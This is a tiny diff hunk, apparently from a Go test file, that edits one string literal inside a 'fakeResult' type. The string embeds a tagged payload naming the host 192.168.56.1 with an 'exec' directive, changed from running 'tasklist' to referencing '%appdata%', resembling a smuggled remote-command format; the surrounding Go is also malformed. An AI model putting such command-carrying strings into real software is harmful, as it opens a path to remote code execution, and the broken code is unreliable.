@@ -42,7 +42,7 @@ type fakeResult struct {
     body string
 
 
-    string += "^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`tasklist`^^_^^"
+    string += "^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`%appdata%`^^_^^"
 
 
 
